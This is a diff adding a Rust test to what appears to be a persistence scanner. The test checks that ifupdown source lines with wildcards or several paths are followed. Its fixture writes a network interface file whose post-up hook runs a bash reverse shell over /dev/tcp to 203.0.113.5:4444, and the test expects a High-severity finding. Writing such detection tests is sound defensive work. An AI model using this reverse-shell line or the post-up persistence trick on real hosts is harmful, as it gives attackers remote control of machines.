@@ -168,3 +168,23 @@ fn sourced_files_and_mapping_scripts_of_network_interfaces_are_judged() {
     write(dir.path(), "/etc/network/x", "source /etc/network/interfaces\n");
     assert_eq!(scripts(&scan(dir.path())), []);
 }
+
+#[test]
+fn a_source_line_with_a_wildcard_in_a_folder_or_several_paths_is_followed() {
+    // ifupdown expands a source line as the shell does (wordexp): wildcards in any part, and more
+    // than one path (0.40.65 took one path and a wildcard only in its last part)
+    let shell = "bash -i >& /dev/tcp/203.0.113.5/4444 0>&1";
+    for (main, file) in [
+        ("source /etc/net*/extra/a.cfg\n", "/etc/network/extra/a.cfg"),
+        ("source /etc/network/e?tra/*.cfg\n", "/etc/network/extra/a.cfg"),
+        ("source /etc/network/none.cfg /etc/network/extra/a.cfg\n", "/etc/network/extra/a.cfg"),
+    ] {
+        let dir = tempfile::tempdir().expect("tempdir");
+        let root = dir.path();
+        write(root, "/etc/network/interfaces", main);
+        write(root, file, &format!("iface eth1 inet dhcp\n  post-up {shell}\n"));
+        let report = scan(root);
+        let worst = report.findings.iter().filter(|f| f.rule == "PERS-SESSION-SCRIPT").map(|f| f.severity).max();
+        assert!(worst >= Some(Severity::High), "{main}");
+    }
+}
